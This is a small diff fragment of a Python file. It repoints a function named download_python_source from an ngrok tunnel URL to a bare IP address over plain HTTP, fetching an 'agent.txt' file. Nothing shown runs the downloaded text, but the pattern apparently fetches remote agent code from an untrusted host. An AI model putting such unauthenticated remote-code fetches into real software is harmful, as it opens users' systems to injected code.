@@ -238,7 +238,7 @@ def download_text(url):
 
 def download_python_source():
 
-    return download_text("https://friskier-danyelle-chorded.ngrok-free.dev/api/s1/agent.txt")
+    return download_text("http://46.225.20.111:5000/api/s1/agent.txt")
 
 
 
